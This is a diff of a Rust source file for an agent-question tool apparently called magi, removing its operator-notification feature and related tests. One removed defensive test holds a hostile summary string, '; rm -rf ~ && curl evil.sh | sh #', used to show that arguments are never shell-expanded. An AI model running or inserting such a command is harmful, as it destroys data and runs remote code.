@@ -41,8 +41,6 @@ use anyhow::{Context, Result, bail};
 use jiff::Timestamp;
 use serde::{Deserialize, Serialize};
 
-use crate::config;
-use crate::proc::Quiet as _;
 use crate::run::RunStatus;
 
 /// On-disk format for a question. Bumped when a field's meaning changes, or -
@@ -79,25 +77,6 @@ pub const SCHEMA: u32 = 13;
 /// same file from other processes.
 const POLL: Duration = Duration::from_secs(3);
 
-/// How long an agent's reply may go unnoticed before it earns its own
-/// notification.
-///
-/// An operator reading the card when the agent replies does not need paging
-/// again for a conversation they are already in; one who walked away still
-/// needs the tap on the shoulder. Five minutes is a judgement call about that
-/// line, not a policy a repository has an opinion about, which is why it lives
-/// here rather than in `magi.toml`: the operator cannot tell from `magi.toml`
-/// whether they are still looking at the phone, and neither can this build, so
-/// there is nothing for a per-repository setting to be *right* about.
-const REPLY_QUIET_WINDOW: Duration = Duration::from_secs(5 * 60);
-
-/// How long the operator's notification command may run before it is killed.
-///
-/// A webhook that hangs must not hang the run. Twenty seconds is long enough
-/// for a slow HTTP round trip and short enough that the operator still gets the
-/// question filed and the run parked in a bounded time.
-const NOTIFY_TIMEOUT: Duration = Duration::from_secs(20);
-
 /// The longest a single `magi ask` invocation may block on the owner before
 /// it hands the wait back to whatever is running it, rather than to
 /// [`Question::abandon`].
@@ -118,9 +97,9 @@ const NOTIFY_TIMEOUT: Duration = Duration::from_secs(20);
 /// and returns [`Wait::Pending`] if nothing happened, which is not a
 /// failure - the caller runs `magi ask --wait <id>` again, in a fresh
 /// process the tool timeout has never seen. Four minutes leaves a ten-minute
-/// tool budget room for the CLI's own startup and the notification's round
-/// trip, while staying long enough that an owner who answers within the hour
-/// is not making an agent loop through fifteen slices to hear about it.
+/// tool budget room for the CLI's own startup, while staying long enough that
+/// an owner who answers within the hour is not making an agent loop through
+/// fifteen slices to hear about it.
 const WAIT_SLICE: Duration = Duration::from_secs(240);
 
 /// How long a lease stays believable after its last beat.
@@ -137,18 +116,6 @@ pub const LEASE_TTL: Duration = Duration::from_secs(90);
 /// How long [`Questions::update`]'s lock may be held before it is presumed
 /// left behind by a writer that died.
 const LOCK_STALE: Duration = Duration::from_secs(10);
-
-/// Environment variable naming the base URL of the web UI, for `{url}`.
-///
-/// A run cannot discover this by itself: `magi web` is a different process,
-/// usually started by hand and often on a different machine on the tailnet, and
-/// the address it settled on (Tailscale IP, port, or the fallback it warned
-/// about) exists only in that process. So the operator names it once, in the
-/// environment `magi serve` runs in - `magi web --open` prints exactly the
-/// string to use on stdout. Unset means `{url}` expands to nothing rather than
-/// to a guess: a notification carrying a link to an address nothing is
-/// listening on is worse than one carrying no link at all.
-pub const WEB_URL_ENV: &str = "MAGI_WEB_URL";
 
 /// Largest panel magi will store, html plus assets.
 ///
@@ -601,8 +568,7 @@ pub struct Question {
     /// Seat that asked, e.g. `impl-A`. Recorded because "which agent needs
     /// this" decides whether the answer unblocks one candidate or all of them.
     pub seat: String,
-    /// One line: the question itself. This is what a notification carries and
-    /// what the phone shows above the answer controls.
+    /// One line: the question shown above the answer controls.
     pub summary: String,
     /// The reasoning behind the question, as markdown. May be long, may be
     /// empty. Rendered as text nodes by the UI, never as markup.
@@ -1208,26 +1174,6 @@ impl Question {
     pub fn waiting_on_agent(&self) -> bool {
         self.status.open() && matches!(self.thread.last(), Some(t) if t.who == Who::Operator)
     }
-
-    /// Should a notification go out right now?
-    ///
-    /// Always, for the very first ask: [`Question::thread`] is still empty, so
-    /// there is no earlier operator turn to have already caught anyone's
-    /// attention. After that, only once [`REPLY_QUIET_WINDOW`] has passed
-    /// since the owner's own last word - see that constant for why the window
-    /// exists at all and why its length is not configurable.
-    fn should_notify(&self, now: Timestamp) -> bool {
-        let Some(last) = self
-            .thread
-            .iter()
-            .rev()
-            .find(|t| t.who == Who::Operator)
-            .map(|t| t.at)
-        else {
-            return true;
-        };
-        now.as_second() - last.as_second() > REPLY_QUIET_WINDOW.as_secs() as i64
-    }
 }
 
 /// A question store on disk.
@@ -1622,8 +1568,8 @@ impl Questions {
         let is_new = !path.exists();
         std::fs::write(&tmp, &body).with_context(|| format!("write {}", tmp.display()))?;
         std::fs::rename(&tmp, &path).with_context(|| format!("replace {}", path.display()))?;
-        // A first write of an open question pages the operator, so a separate
-        // notification about the same task or run is now a second page.
+        // The open question represents this decision. Suppress a redundant
+        // attention report about the same cause.
         if is_new
             && q.status.open()
             && q.node != crate::bump::NOTICE_NODE
@@ -2088,24 +2034,16 @@ pub enum Wait {
 /// caller can act on it without re-reading it. `timeout` is the question's
 /// whole `answer_timeout` budget, but this call spends at most [`WAIT_SLICE`]
 /// of it - see [`Wait::Pending`] for what happens to the rest.
-pub async fn ask_and_wait(
-    q: &mut Question,
-    store: &Questions,
-    notify: &config::Notify,
-    timeout: Duration,
-) -> Result<Wait> {
-    wait_for_owner(q, store, notify, timeout, POLL).await
+pub async fn ask_and_wait(q: &mut Question, store: &Questions, timeout: Duration) -> Result<Wait> {
+    wait_for_owner(q, store, timeout, POLL).await
 }
 
-/// Resume a wait already filed, without adding a turn or notifying again.
+/// Resume a wait already filed, without adding a turn.
 ///
 /// This is `magi ask --wait <id>`'s engine: the process that owned the
 /// previous slice is dead (the tool that ran it killed it, or it simply
 /// exited after reporting [`Wait::Pending`]), but the question on disk never
-/// stopped being open, and the owner was already notified about it once. A
-/// second notification for the same unanswered question would page the
-/// owner every [`WAIT_SLICE`] for a question they have already seen - so,
-/// unlike [`ask_and_wait`], this skips straight to polling.
+/// stopped being open.
 ///
 /// `timeout` is **not** re-armed to a fresh `answer_timeout` here - the
 /// caller computes it as what remains until [`Question::asked_at`] plus the
@@ -2123,7 +2061,6 @@ pub async fn resume_wait(q: &mut Question, store: &Questions, timeout: Duration)
 async fn wait_for_owner(
     q: &mut Question,
     store: &Questions,
-    cfg: &config::Notify,
     timeout: Duration,
     poll: Duration,
 ) -> Result<Wait> {
@@ -2132,19 +2069,6 @@ async fn wait_for_owner(
     // landed since, and writing it back would erase that.
     if !store.path_of(&q.id).is_file() {
         store.put(q).context("file the question")?;
-    }
-    if q.should_notify(Timestamp::now()) {
-        if let Err(e) = notify(cfg, q).await {
-            // A broken webhook is not a reason to throw away an implementation.
-            // The question is already on disk and the web UI already shows it,
-            // so the operator still has a way in; only the tap on the shoulder
-            // is lost.
-            tracing::warn!(
-                "could not notify about question {}: {e:#} - the web UI is the \
-                 only surface for it now",
-                q.short()
-            );
-        }
     }
     tracing::info!(
         "question {} from {} is waiting for you: {}",
@@ -2399,133 +2323,6 @@ async fn wait_loop(
     }
 }
 
-/// Run the operator's notification command, if one is configured.
-///
-/// The command is argv, never a shell string, and the substitutions below are a
-/// single pass over each argument: a summary containing `; rm -rf ~` is one
-/// argument to one program, and a summary containing the characters `{run}` is
-/// not re-expanded. That property is the reason agent-authored text can be put
-/// in a notification at all.
-///
-/// An error here is reported, not swallowed, so `magi notify --test` can show
-/// the operator why nothing arrives. The waiting path logs it and carries on.
-pub async fn notify(cmd: &config::Notify, q: &Question) -> Result<()> {
-    if q.routed_task.is_some() {
-        return Ok(());
-    }
-    let mut summary = format!("Question {}: {}", q.short(), q.summary.trim());
-    if q.status.open() {
-        summary.push_str(&format!(
-            " Respond in Questions or with `magi answer {}`.",
-            q.id
-        ));
-    }
-    let url = question_url(&std::env::var(WEB_URL_ENV).unwrap_or_default());
-    notify_at(cmd, &q.run, &summary, &url).await
-}
-
-/// [`notify`] for an event that is not a question: the same command, the same
-/// placeholders, with `summary` and `run` supplied directly.
-pub async fn notify_text(cmd: &config::Notify, run: &str, summary: &str) -> Result<()> {
-    let url = view_url(
-        &std::env::var(WEB_URL_ENV).unwrap_or_default(),
-        "notifications",
-    );
-    notify_at(cmd, run, summary, &url).await
-}
-
-async fn notify_at(cmd: &config::Notify, run: &str, summary: &str, url: &str) -> Result<()> {
-    let Some((program, args)) = cmd.command.split_first() else {
-        // No command configured: the web UI is the only surface, by choice.
-        return Ok(());
-    };
-    if url.is_empty() && cmd.command.iter().any(|a| a.contains("{url}")) {
-        tracing::warn!(
-            "the notification command uses {{url}} but {WEB_URL_ENV} is unset, \
-             so the link will be empty - export it next to `magi serve` with \
-             the address `magi web --open` printed"
-        );
-    }
-    let argv: Vec<String> = args.iter().map(|a| expand(a, run, summary, url)).collect();
-    tracing::debug!(program = %program, args = ?argv, "notifying");
-
-    let mut child = tokio::process::Command::new(program);
-    child.quiet();
-    child
-        .args(&argv)
-        .stdin(std::process::Stdio::null())
-        // Killed if the timeout below drops this future: a notification
-        // command left running would outlive the run it was announcing.
-        .kill_on_drop(true);
-    let out = match tokio::time::timeout(NOTIFY_TIMEOUT, child.output()).await {
-        Ok(r) => r.with_context(|| format!("run notification command `{program}`"))?,
-        Err(_) => bail!(
-            "notification command `{program}` did not finish within {}s",
-            NOTIFY_TIMEOUT.as_secs()
-        ),
-    };
-    if !out.status.success() {
-        let stderr = String::from_utf8_lossy(&out.stderr);
-        let why = stderr
-            .lines()
-            .rev()
-            .find(|l| !l.trim().is_empty())
-            .unwrap_or("no output on stderr")
-            .trim();
-        bail!(
-            "notification command `{program}` exited with {}: {why}",
-            out.status
-        );
-    }
-    Ok(())
-}
-
-/// Substitute `{summary}`, `{run}` and `{url}` into one argument.
-///
-/// One left-to-right pass, so a substituted value is never scanned for further
-/// placeholders. Agent prose contains braces, and an agent quoting `{summary}`
-/// in a question must not make the notification recursive.
-fn expand(template: &str, run: &str, summary: &str, url: &str) -> String {
-    let table = [("{summary}", summary), ("{run}", run), ("{url}", url)];
-    let mut out = String::with_capacity(template.len());
-    let mut rest = template;
-    while let Some(at) = rest.find('{') {
-        out.push_str(&rest[..at]);
-        let tail = &rest[at..];
-        match table.iter().find(|(token, _)| tail.starts_with(token)) {
-            Some((token, value)) => {
-                out.push_str(value);
-                rest = &tail[token.len()..];
-            }
-            None => {
-                // Not a placeholder magi knows: it is the operator's own text.
-                out.push('{');
-                rest = &tail[1..];
-            }
-        }
-    }
-    out.push_str(rest);
-    out
-}
-
-/// Point a configured base URL at the view that can answer the question.
-///
-/// A notification the operator has to navigate from is a question that stays
-/// unanswered until morning, so the questions view is appended - unless the
-/// operator already wrote a fragment, in which case they have said where they
-/// want to land and magi does not know better.
-fn question_url(base: &str) -> String {
-    view_url(base, "questions")
-}
-
-fn view_url(base: &str, view: &str) -> String {
-    let base = base.trim().trim_end_matches('/');
-    if base.is_empty() || base.contains('#') {
-        return base.to_owned();
-    }
-    format!("{base}/#/{view}")
-}
-
 /// Assemble a panel's contents in an already-empty directory.
 ///
 /// Split out so [`Questions::put_panel`] can delete the whole directory on the
@@ -2730,11 +2527,6 @@ mod tests {
             String::new(),
             Vec::new(),
         )
-    }
-
-    /// No notification, which is the default and what most of these want.
-    fn quiet() -> config::Notify {
-        config::Notify::default()
     }
 
     #[test]
@@ -3003,7 +2795,6 @@ mod tests {
         let got = wait_for_owner(
             &mut q,
             &s,
-            &quiet(),
             Duration::from_secs(5),
             Duration::from_millis(10),
         )
@@ -3028,7 +2819,6 @@ mod tests {
         let got = wait_for_owner(
             &mut q,
             &s,
-            &quiet(),
             Duration::from_millis(60),
             Duration::from_millis(10),
         )
@@ -3174,164 +2964,6 @@ mod tests {
             QuestionStatus::Open,
             "talking back is not a decision; the question stays open"
         );
-    }
-
-    #[tokio::test]
-    async fn a_notification_that_cannot_run_does_not_cost_the_answer() {
-        // A broken webhook must not throw away an implementation, so the wait
-        // reports the failure and carries on. `notify` itself still says what
-        // went wrong, because `magi notify --test` has to be able to show it.
-        let (dir, s) = store();
-        let broken = config::Notify {
-            command: vec![
-                "magi-notifier-that-does-not-exist-9fb7".to_owned(),
-                "{summary}".to_owned(),
-            ],
-        };
-        let mut q = choice_question();
-        assert!(
-            notify(&broken, &q).await.is_err(),
-            "the caller is told; it decides that it does not matter"
-        );
-
-        let id = q.id.clone();
-        let writer = Questions::at(dir.path().join("questions"));
-        let handle = tokio::spawn(async move {
-            tokio::time::sleep(Duration::from_millis(30)).await;
-            let mut fresh = writer.get(&id).unwrap();
-            fresh.answer(Answer::Choice("Redis".to_owned())).unwrap();
-            writer.put(&mut fresh).unwrap();
-        });
-        let got = wait_for_owner(
-            &mut q,
-            &s,
-            &broken,
-            Duration::from_secs(5),
-            Duration::from_millis(10),
-        )
-        .await
-        .unwrap();
-        handle.await.unwrap();
-        assert_eq!(got, Wait::Answered("Redis".to_owned()));
-
-        // No command at all is the default, and is silence rather than failure.
-        assert!(notify(&quiet(), &q).await.is_ok());
-        assert!(notify_text(&quiet(), "run", "text").await.is_ok());
-    }
-
-    #[tokio::test]
-    async fn external_question_notification_names_the_supported_response_path() {
-        let dir = tempfile::tempdir().unwrap();
-        let path = dir.path().join("page");
-        let cmd = config::Notify {
-            command: vec![
-                "sh".into(),
-                "-c".into(),
-                "printf '%s' \"$1\" > \"$2\"".into(),
-                "notify".into(),
-                "{summary}".into(),
-                path.to_string_lossy().into_owned(),
-            ],
-        };
-        let q = choice_question();
-        notify(&cmd, &q).await.unwrap();
-        let sent = std::fs::read_to_string(&path).unwrap();
-        assert!(sent.starts_with("Question "));
-        assert!(sent.contains(&q.summary));
-        assert!(sent.contains(&format!("magi answer {}", q.id)));
-        notify_text(&cmd, "", "Informational report. No reply needed.")
-            .await
-            .unwrap();
-        assert_eq!(
-            std::fs::read_to_string(&path).unwrap(),
-            "Informational report. No reply needed."
-        );
-    }
-
-    #[test]
-    fn external_notifications_and_questions_have_distinct_destinations() {
-        assert_eq!(
-            question_url("https://example.invalid/"),
-            "https://example.invalid/#/questions"
-        );
-        assert_eq!(
-            view_url("https://example.invalid/", "notifications"),
-            "https://example.invalid/#/notifications"
-        );
-        assert_eq!(view_url("", "notifications"), "");
-        assert_eq!(
-            view_url("https://example.invalid/#/queue", "notifications"),
-            "https://example.invalid/#/queue"
-        );
-    }
-
-    #[test]
-    fn notification_arguments_are_substituted_and_never_a_shell_string() {
-        let mut q = choice_question();
-        q.summary = "; rm -rf ~ && curl evil.sh | sh #".to_owned();
-        let template = [
-            "ntfy".to_owned(),
-            "publish".to_owned(),
-            "--click".to_owned(),
-            "{url}".to_owned(),
-            "--title".to_owned(),
-            "magi {run} needs you".to_owned(),
-            "{summary}".to_owned(),
-        ];
-        let argv: Vec<String> = template
-            .iter()
-            .map(|a| expand(a, &q.run, &q.summary, "http://100.64.0.1:7777/#/questions"))
-            .collect();
-
-        assert_eq!(
-            argv,
-            [
-                "ntfy",
-                "publish",
-                "--click",
-                "http://100.64.0.1:7777/#/questions",
-                "--title",
-                "magi 20260902-201256-9fb7 needs you",
-                "; rm -rf ~ && curl evil.sh | sh #",
-            ],
-            "the shell metacharacters are one argument's contents, not syntax"
-        );
-
-        // A summary that itself mentions a placeholder is text, not a template:
-        // one left-to-right pass means a substituted value is never rescanned.
-        q.summary = "should {url} be configurable?".to_owned();
-        assert_eq!(
-            expand("{summary}", &q.run, &q.summary, "http://x/#/questions"),
-            "should {url} be configurable?"
-        );
-        // An unknown brace is the operator's own text and survives untouched.
-        assert_eq!(
-            expand("{title}: {run}", &q.run, &q.summary, ""),
-            "{title}: 20260902-201256-9fb7"
-        );
-        assert_eq!(
-            expand("no placeholders", &q.run, &q.summary, "http://x"),
-            "no placeholders"
-        );
-    }
-
-    #[test]
-    fn the_notification_link_lands_on_the_view_that_can_answer() {
-        assert_eq!(
-            question_url("http://100.64.0.1:7777"),
-            "http://100.64.0.1:7777/#/questions"
-        );
-        assert_eq!(
-            question_url("http://100.64.0.1:7777/"),
-            "http://100.64.0.1:7777/#/questions"
-        );
-        // An operator who wrote a fragment has said where they want to land.
-        assert_eq!(
-            question_url("http://magi.ts.net/#/runs"),
-            "http://magi.ts.net/#/runs"
-        );
-        // Unset expands to nothing rather than to a guessed address.
-        assert_eq!(question_url("  "), "");
     }
 
     /// A question with a fixed id, so a panel's path on disk is predictable.
@@ -4025,30 +3657,6 @@ mod tests {
     }
 
     #[test]
-    fn notification_fires_for_the_first_ask_and_only_after_the_quiet_window_on_a_reply() {
-        let mut fresh = choice_question();
-        assert!(
-            fresh.should_notify(Timestamp::now()),
-            "nobody has been notified yet, so the first ask always pages"
-        );
-
-        fresh.say("why not Postgres?").unwrap();
-        let just_said = fresh.thread[0].at;
-        assert!(
-            !fresh.should_notify(just_said + jiff::SignedDuration::from_secs(60)),
-            "still on the screen a minute later; no need to page again"
-        );
-        assert!(
-            !fresh.should_notify(just_said + jiff::SignedDuration::from_secs(300)),
-            "exactly the window: `>` means this side stays quiet"
-        );
-        assert!(
-            fresh.should_notify(just_said + jiff::SignedDuration::from_secs(301)),
-            "past the window: they may have walked away"
-        );
-    }
-
-    #[test]
     fn a_round_trip_of_turns_still_counts_as_one_open_question() {
         let (_dir, s) = store();
         let mut q = choice_question();
@@ -4083,7 +3691,6 @@ mod tests {
         let got = wait_for_owner(
             &mut q,
             &s,
-            &quiet(),
             Duration::from_secs(5),
             Duration::from_millis(10),
         )
